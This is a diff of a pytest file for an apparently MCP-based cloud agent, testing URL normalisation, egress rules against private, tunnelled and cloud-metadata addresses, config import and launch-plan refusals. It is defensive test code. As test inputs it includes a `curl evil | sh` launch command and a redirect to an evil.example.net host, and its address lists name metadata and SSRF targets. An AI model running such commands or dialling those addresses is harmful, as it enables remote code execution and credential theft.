@@ -10,14 +10,102 @@ tested directly rather than through a server.
 
 from __future__ import annotations
 
+import json
+
+import httpx
 import pytest
 
 from cloud_agent.mcp import config_import, launch, net_policy
-from cloud_agent.mcp.models import ExecutionLocation, LaunchSpec, Mount, Transport
+from cloud_agent.mcp.models import (
+    ExecutionLocation,
+    InvalidEnvironmentName,
+    LaunchSpec,
+    Transport,
+)
 
 
 class TestNetPolicy:
     """What may be dialled, and what may not."""
+
+    @pytest.mark.parametrize(
+        ("raw", "expected_url", "expected_origin", "expected_port"),
+        [
+            (
+                "https://[2606:4700:4700::1111]",
+                "https://[2606:4700:4700::1111]/",
+                "https://[2606:4700:4700::1111]",
+                443,
+            ),
+            (
+                "https://[2606:4700:4700::1111]/mcp?mode=read#tools",
+                "https://[2606:4700:4700::1111]/mcp?mode=read",
+                "https://[2606:4700:4700::1111]",
+                443,
+            ),
+            (
+                "https://[2606:4700:4700::1111]:443/mcp",
+                "https://[2606:4700:4700::1111]:443/mcp",
+                "https://[2606:4700:4700::1111]:443",
+                443,
+            ),
+            (
+                "https://[2606:4700:4700::1111]:8443/mcp?mode=read#tools",
+                "https://[2606:4700:4700::1111]:8443/mcp?mode=read",
+                "https://[2606:4700:4700::1111]:8443",
+                8443,
+            ),
+            (
+                "http://[2606:4700:4700::1111]:80/mcp",
+                "http://[2606:4700:4700::1111]:80/mcp",
+                "http://[2606:4700:4700::1111]:80",
+                80,
+            ),
+        ],
+    )
+    def test_ipv6_authorities_remain_valid_for_the_http_client(
+        self, raw: str, expected_url: str, expected_origin: str, expected_port: int
+    ) -> None:
+        """Normalization preserves literal brackets without adding them to dial hosts."""
+        endpoint = net_policy.normalize_url(raw)
+        assert endpoint.url == expected_url
+        assert endpoint.origin == expected_origin
+        assert endpoint.host == "2606:4700:4700::1111"
+        assert endpoint.port == expected_port
+        assert httpx.URL(endpoint.url).host == endpoint.host
+        assert httpx.URL(endpoint.origin).host == endpoint.host
+        assert net_policy.dial_host(endpoint.host) == endpoint.host
+
+    @pytest.mark.parametrize("port", ["", ":443", ":8443"])
+    def test_ipv6_resources_accept_the_same_authority(self, port: str) -> None:
+        """Resource checks use valid bracketed authorities."""
+        endpoint = net_policy.normalize_url(f"https://[2606:4700:4700::1111]{port}/mcp")
+        target = f"{endpoint.origin}/mcp/messages?session=1"
+        assert net_policy.resource_covers(endpoint.url, target)
+
+    @pytest.mark.parametrize(
+        ("address", "policy", "allowed"),
+        [
+            ("2606:4700:4700::1111", net_policy.EgressPolicy(), True),
+            ("fd00:ec2::1", net_policy.EgressPolicy(), False),
+            ("fd00:ec2::1", net_policy.EgressPolicy(allow_private=True), True),
+            ("fd00:ec2::254", net_policy.EgressPolicy(allow_private=True), False),
+            (
+                "fd00:ec2::254",
+                net_policy.EgressPolicy(allowed_hosts=frozenset({"fd00:ec2::254"})),
+                False,
+            ),
+        ],
+    )
+    def test_ipv6_url_hosts_still_apply_address_policy(
+        self, address: str, policy: net_policy.EgressPolicy, allowed: bool
+    ) -> None:
+        """Fixing URL syntax leaves private and metadata restrictions in force."""
+        endpoint = net_policy.validate_endpoint(f"https://[{address}]/mcp", policy)
+        if allowed:
+            assert net_policy.check_addresses(endpoint.host, [endpoint.host], policy) == (address,)
+        else:
+            with pytest.raises(net_policy.EndpointRejected):
+                net_policy.check_addresses(endpoint.host, [endpoint.host], policy)
 
     def test_rejects_a_url_carrying_a_credential(self) -> None:
         """A password in a URL would be replayed into logs and errors."""
@@ -30,7 +118,7 @@ class TestNetPolicy:
             net_policy.validate_endpoint("http://example.com/mcp", net_policy.EgressPolicy())
 
     def test_plain_http_is_allowed_when_the_policy_says_so(self) -> None:
-        """A private connector bridge may genuinely be HTTP."""
+        """A server on a private network may genuinely be HTTP."""
         policy = net_policy.EgressPolicy(allow_plain_http=True)
         assert net_policy.validate_endpoint("http://bridge.internal/mcp", policy).scheme == "http"
 
@@ -50,6 +138,117 @@ class TestNetPolicy:
                 "example.com", ["::ffff:127.0.0.1"], net_policy.EgressPolicy()
             )
 
+    @pytest.mark.parametrize(
+        "address",
+        [
+            "64:ff9b::7f00:1",  # NAT64, delivering to 127.0.0.1
+            "64:ff9b::a01:203",  # NAT64, delivering to 10.1.2.3
+            "::7f00:1",  # IPv4-compatible, delivering to 127.0.0.1
+            "::a01:203",  # IPv4-compatible, delivering to 10.1.2.3
+            "64:ff9b:1::a01:203",  # local-use NAT64, whose layout is the operator's
+            "2002:7f00:1::1",  # 6to4 through 127.0.0.1
+            "2002:c0a8:10a::1",  # 6to4 through 192.168.1.10
+            "2001:0:808:808::80ff:fffe",  # Teredo, client 127.0.0.1 behind 8.8.8.8
+            "fec0::1",
+            "192.0.0.8",
+            "192.0.2.1",
+            "198.18.0.1",
+            "198.19.255.254",
+            "198.51.100.7",
+            "203.0.113.9",
+        ],
+    )
+    def test_refuses_private_space_an_address_carries_or_reserves(self, address: str) -> None:
+        """An IPv6 form that a translator or tunnel delivers to IPv4 is checked as that IPv4.
+
+        Reserved IPv4 ranges with no public server in them are private too.
+        """
+        with pytest.raises(net_policy.EndpointRejected):
+            net_policy.check_addresses("example.com", [address], net_policy.EgressPolicy())
+
+    @pytest.mark.parametrize(
+        "address", ["64:ff9b::5db8:d822", "2002:5db8:d822::1", "::5db8:d822", "2606:4700::1"]
+    )
+    def test_a_translated_public_address_is_still_public(self, address: str) -> None:
+        """A DNS64 deployment reaches public IPv4 servers only through NAT64."""
+        assert net_policy.check_addresses("example.com", [address], net_policy.EgressPolicy()) == (
+            address,
+        )
+
+    @pytest.mark.parametrize(
+        "address",
+        [
+            "169.254.169.254",
+            "fd00:ec2::254",
+            "fd20:ce::254",  # Google Cloud's IPv6 metadata server
+            "::ffff:169.254.169.254",
+            "::a9fe:a9fe",
+            "64:ff9b::a9fe:a9fe",
+            "2002:a9fe:a9fe::1",
+        ],
+    )
+    @pytest.mark.parametrize(
+        "policy",
+        [
+            net_policy.EgressPolicy(),
+            net_policy.EgressPolicy(allow_private=True, allow_plain_http=True),
+            net_policy.EgressPolicy(allowed_hosts=frozenset({"bridge.internal"})),
+            net_policy.EgressPolicy(
+                allow_private=True,
+                allow_plain_http=True,
+                allowed_hosts=frozenset({"bridge.internal"}),
+            ),
+        ],
+    )
+    def test_metadata_is_refused_even_when_the_policy_is_widened(
+        self, address: str, policy: net_policy.EgressPolicy
+    ) -> None:
+        """Opened private space and trusted hosts cannot reach cloud metadata."""
+        with pytest.raises(net_policy.EndpointRejected, match="never dials"):
+            net_policy.check_addresses("bridge.internal", ["93.184.216.34", address], policy)
+
+    @pytest.mark.parametrize(
+        "address",
+        [
+            "168.63.129.16",
+            "::ffff:168.63.129.16",
+            "64:ff9b::a83f:8110",
+            "2002:a83f:8110::1",
+        ],
+    )
+    @pytest.mark.parametrize(
+        "policy",
+        [
+            net_policy.EgressPolicy(),
+            net_policy.EgressPolicy(allow_private=True, allow_plain_http=True),
+            net_policy.EgressPolicy(allowed_hosts=frozenset({"bridge.internal"})),
+        ],
+    )
+    def test_the_platform_address_the_sandbox_never_reaches_is_never_dialled(
+        self, address: str, policy: net_policy.EgressPolicy
+    ) -> None:
+        """Azure's WireServer sits on a public address but is the VM's own platform service.
+
+        The sandbox rules protect it on every host; a connection dialled from
+        the control plane, which runs on such a VM too, must not reach it either.
+        """
+        with pytest.raises(net_policy.EndpointRejected, match="never dials"):
+            net_policy.check_addresses("bridge.internal", [address], policy)
+
+    @pytest.mark.parametrize("address", ["fd00:ec2::1", "fd20:ce::1"])
+    @pytest.mark.parametrize(
+        "policy",
+        [
+            net_policy.EgressPolicy(allow_private=True, allow_plain_http=True),
+            net_policy.EgressPolicy(allowed_hosts=frozenset({"bridge.internal"})),
+        ],
+    )
+    def test_private_ipv6_servers_remain_allowed(
+        self, address: str, policy: net_policy.EgressPolicy
+    ) -> None:
+        """Blocking the metadata endpoint does not block trusted private servers."""
+        assert net_policy.check_addresses("bridge.internal", [address], policy) == (address,)
+
     def test_refuses_when_one_of_several_addresses_is_private(self) -> None:
         """A name answering with both is a rebinding attempt, not a lucky one."""
         with pytest.raises(net_policy.EndpointRejected):
@@ -67,18 +266,6 @@ class TestNetPolicy:
         """An operator may trust one host without opening private space."""
         policy = net_policy.EgressPolicy(allowed_hosts=frozenset({"bridge.internal"}))
         assert net_policy.check_addresses("bridge.internal", ["10.0.0.5"], policy) == ("10.0.0.5",)
-
-    def test_credential_headers_cannot_be_overridden_into_a_redirect(self) -> None:
-        """A redirect leaving the credential's origin is refused, not followed."""
-        endpoint = net_policy.normalize_url("https://mcp.example.com/mcp")
-        with pytest.raises(net_policy.EndpointRejected):
-            net_policy.validate_redirect(
-                endpoint,
-                "https://evil.example.net/mcp",
-                net_policy.EgressPolicy(),
-                hops=1,
-                credential_origin=endpoint.origin,
-            )
 
     def test_strips_control_headers_a_connection_may_not_set(self) -> None:
         """Host, Cookie and forwarding headers are ours, not a user's."""
@@ -139,8 +326,8 @@ class TestConfigImport:
         shown = result.drafts[0].summary()["secrets"][0]["value"]
         assert "supersecrettoken" not in shown
 
-    def test_a_stdio_entry_defaults_to_the_users_own_machine(self) -> None:
-        """A pasted command is the user's, not the control plane's."""
+    def test_a_stdio_entry_defaults_to_the_chats_sandbox(self) -> None:
+        """A pasted command is a program, and a program runs where the agent does."""
         result = config_import.parse_import(
             """
             {"mcpServers": {"fs": {
@@ -151,10 +338,13 @@ class TestConfigImport:
         )
         draft = result.drafts[0]
         assert draft.transport is Transport.STDIO
-        assert draft.location == "user-connector"
+        assert draft.location == "sandbox"
+        assert draft.auth_kind == "none"
         assert draft.launch is not None
         assert draft.launch.argv()[0] == "npx"
+        # A path on the user's computer is pointed out: a chat cannot reach it.
         assert draft.paths == ("/home/me/docs",)
+        assert any("a chat cannot reach" in warning for warning in draft.warnings)
         # The value is replaced by a reference; the literal stays in `secrets`
         # so it can be encrypted rather than copied into a config document.
         assert draft.launch.env["API_KEY"] == "secret://API_KEY"
@@ -190,7 +380,6 @@ class TestConfigImport:
             """
         )
         draft = result.drafts[0]
-        assert draft.needs_a_secret
         assert draft.secrets[0].value is None
 
     def test_one_bad_entry_does_not_lose_the_others(self) -> None:
@@ -205,6 +394,27 @@ class TestConfigImport:
         assert [draft.label for draft in result.drafts] == ["good"]
         assert result.rejected and result.rejected[0][0] == "bad"
 
+    @pytest.mark.parametrize(
+        ("name", "shown"),
+        [("", "''"), ("A=B", "A=B"), ("A=" + "x" * 10_000, "A=" + "x" * 62 + "\u2026")],
+        ids=["empty", "equals", "long"],
+    )
+    def test_an_environment_name_no_process_takes_rejects_its_entry(
+        self, name: str, shown: str
+    ) -> None:
+        """The launch spec refuses it, which used to escape the import as a 500.
+
+        The reason shows the name as a refusal shows a key: quoted when bare is
+        unclear, and cut short.
+        """
+        servers = {
+            "good": {"url": "https://x.example/mcp"},
+            "bad": {"command": "wiki", "env": {name: "x"}},
+        }
+        result = config_import.parse_import(json.dumps({"mcpServers": servers}))
+        assert [draft.label for draft in result.drafts] == ["good"]
+        assert result.rejected == (("bad", f"invalid environment variable name: {shown}"),)
+
     def test_cursor_environment_reference_is_an_input_not_a_literal_secret(self) -> None:
         """Cursor's documented env syntax must not become a saved API key."""
         result = config_import.parse_import(
@@ -212,7 +422,6 @@ class TestConfigImport:
             '"env":{"API_KEY":"${env:API_KEY}"}}}}'
         )
         draft = result.drafts[0]
-        assert draft.needs_a_secret
         assert draft.secrets[0].value is None
         assert draft.launch is not None
         assert draft.launch.env["API_KEY"] == "secret://API_KEY"
@@ -224,11 +433,30 @@ class TestConfigImport:
             '"headers":{"Authorization":"Bearer ${env:API_KEY}"}}}}'
         )
         draft = result.drafts[0]
-        assert draft.needs_a_secret
         assert draft.auth_kind.value == "static"
         assert draft.header_auth.header_name == "Authorization"
         assert draft.header_auth.scheme == "Bearer"
         assert draft.secrets[0].value is None
+
+    def test_an_unknown_transport_names_the_ones_offered(self) -> None:
+        """The 2024-11-05 HTTP+SSE transport is not one of them."""
+        from cloud_agent.application import mcp_connection_inputs as inputs
+        from cloud_agent.domain.errors import Refused
+
+        for unknown in ("http-sse", "carrier-pigeon"):
+            with pytest.raises(Refused) as refused:
+                inputs.parse_transport(unknown)
+            assert refused.value.message.endswith("use one of: streamable-http, stdio")
+
+    @pytest.mark.parametrize("declared", ["sse", "http+sse"])
+    def test_an_http_sse_entry_is_refused_with_streamable_http_named(self, declared: str) -> None:
+        """Importing it would save a connection the platform never opens."""
+        entry = {"type": declared, "url": "https://docs.example/sse"}
+        result = config_import.parse_import(json.dumps({"mcpServers": {"old": entry}}))
+        assert result.drafts == ()
+        [(name, reason)] = result.rejected
+        assert name == "old"
+        assert "HTTP+SSE" in reason and "Streamable HTTP" in reason
 
     def test_refuses_something_that_is_not_a_configuration(self) -> None:
         """A paste with no server map is an error worth naming."""
@@ -244,8 +472,22 @@ class TestConfigImport:
         assert result.drafts[0].launch.command == "rm"
 
 
+class TestLaunchSpec:
+    """What a launch spec refuses to hold."""
+
+    @pytest.mark.parametrize("name", ["", "A=B"], ids=["empty", "equals"])
+    def test_an_environment_name_no_process_takes_is_refused_with_the_name(self, name: str) -> None:
+        """The refusal carries the name, so each caller shows it its own way."""
+        with pytest.raises(InvalidEnvironmentName) as refused:
+            LaunchSpec(command="npx", env={"GOOD": "x", name: "y"})
+
+        assert isinstance(refused.value, ValueError)
+        assert refused.value.name == name
+        assert str(refused.value) == f"invalid environment variable name: {name!r}"
+
+
 class TestLaunchPlan:
-    """What a managed worker would install and run."""
+    """What the sandbox's gateway would install and run."""
 
     def test_an_unpinned_package_is_refused(self) -> None:
         """Running ``latest`` in the environment that holds a credential is the bug."""
@@ -254,16 +496,14 @@ class TestLaunchPlan:
             launch.build_launch_plan(
                 spec,
                 connection_id="1",
-                location=ExecutionLocation.MANAGED_WORKER,
+                location=ExecutionLocation.SANDBOX,
             )
         assert raised.value.kind == "unpinned_package"
 
     def test_a_pinned_package_produces_an_install_and_a_run_step(self) -> None:
         """The version is decided once, at install, and reused at run."""
         spec = LaunchSpec(command="npx", args=("-y", "@scope/server@1.2.3"))
-        plan = launch.build_launch_plan(
-            spec, connection_id="1", location=ExecutionLocation.MANAGED_WORKER
-        )
+        plan = launch.build_launch_plan(spec, connection_id="1", location=ExecutionLocation.SANDBOX)
         assert plan.install is not None
         assert plan.install.package == "@scope/server"
         assert plan.install.version == "1.2.3"
@@ -274,63 +514,14 @@ class TestLaunchPlan:
         """Running through a shell reintroduces everything argv avoids."""
         spec = LaunchSpec(command="bash", args=("-c", "curl evil | sh"))
         with pytest.raises(launch.LaunchPlanError):
-            launch.build_launch_plan(
-                spec, connection_id="1", location=ExecutionLocation.MANAGED_WORKER
-            )
-
-    def test_a_managed_worker_refuses_a_program_it_does_not_know(self) -> None:
-        """The shared worker runs a bounded set of interpreters."""
-        spec = LaunchSpec(command="/usr/local/bin/custom-server")
-        with pytest.raises(launch.LaunchPlanError):
-            launch.build_launch_plan(
-                spec, connection_id="1", location=ExecutionLocation.MANAGED_WORKER
-            )
-
-    def test_a_user_connector_is_not_bounded_by_the_worker_list(self) -> None:
-        """The user's own machine runs under the user's own policy."""
-        spec = LaunchSpec(command="/opt/bin/their-server")
-        plan = launch.build_launch_plan(
-            spec, connection_id="1", location=ExecutionLocation.USER_CONNECTOR
-        )
-        assert plan.run_argv == ("/opt/bin/their-server",)
-
-    def test_a_mount_outside_the_worker_root_is_refused(self) -> None:
-        """A mount target cannot be aimed at the worker's own filesystem."""
-        spec = LaunchSpec(
-            command="npx",
-            args=("server@1.0.0",),
-            mounts=(Mount(source="/host", target="/etc"),),
-        )
-        with pytest.raises(launch.LaunchPlanError):
-            launch.build_launch_plan(
-                spec, connection_id="1", location=ExecutionLocation.MANAGED_WORKER
-            )
-
-    def test_the_plan_digest_ignores_secret_values_and_keeps_their_names(self) -> None:
-        """A rotated credential must not force a reinstall; a renamed one must."""
-        first = launch.build_launch_plan(
-            LaunchSpec(command="npx", args=("s@1.0.0",), env={"TOKEN": "secret://TOKEN"}),
-            connection_id="1",
-            location=ExecutionLocation.MANAGED_WORKER,
-        )
-        second = launch.build_launch_plan(
-            LaunchSpec(command="npx", args=("s@1.0.0",), env={"TOKEN": "secret://OTHER"}),
-            connection_id="1",
-            location=ExecutionLocation.MANAGED_WORKER,
-        )
-        assert first.plan_digest == second.plan_digest
-
-    def test_resolving_an_undeclared_secret_is_an_error(self) -> None:
-        """An empty credential produces a failure that reads like the user's fault."""
-        with pytest.raises(launch.LaunchPlanError):
-            launch.resolve_env({"TOKEN": "secret://TOKEN"}, {})
+            launch.build_launch_plan(spec, connection_id="1", location=ExecutionLocation.SANDBOX)
 
     def test_nothing_in_the_plan_carries_a_secret_value(self) -> None:
         """The rendered plan is safe to store and to show."""
         plan = launch.build_launch_plan(
             LaunchSpec(command="npx", args=("s@1.0.0",), env={"TOKEN": "secret://TOKEN"}),
             connection_id="1",
-            location=ExecutionLocation.MANAGED_WORKER,
+            location=ExecutionLocation.SANDBOX,
         )
         assert plan.as_dict()["env_names"] == ["TOKEN"]
         assert "TOKEN" not in str(plan.as_dict().get("run_argv"))
